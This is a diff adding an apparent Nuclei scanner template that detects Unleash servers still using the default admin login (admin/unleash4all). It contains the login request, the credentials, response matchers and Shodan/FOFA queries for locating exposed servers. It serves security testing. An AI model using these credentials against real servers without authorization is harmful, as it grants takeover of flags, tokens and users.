@@ -1,0 +1,45 @@
+id: unleash-default-login
+
+info:
+  name: Unleash - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Unleash creates the admin user admin with the password unleash4all when the user table is empty and UNLEASH_DEFAULT_ADMIN_USERNAME and UNLEASH_DEFAULT_ADMIN_PASSWORD are not set. An attacker who logs in with these credentials controls every feature flag, environment, API token and user of the feature management server.
+  reference:
+    - https://github.com/Unleash/unleash/blob/v8.3.1/src/lib/services/user-service.ts
+    - https://docs.getunleash.io/using-unleash/deploy/getting-started
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: getunleash
+    product: unleash
+    shodan-query: http.favicon.hash:-608690655
+    fofa-query: icon_hash="-608690655"
+  tags: unleash,default-login
+
+variables:
+  username: "admin"
+  password: "unleash4all"
+
+http:
+  - raw:
+      - |
+        POST /auth/simple/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"username":"{{username}}","password":"{{password}}"}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"username\"\\s*:\\s*\"admin\"", body)'
+          - 'contains_all(body, "\"accountType\"", "\"loginAttempts\"")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
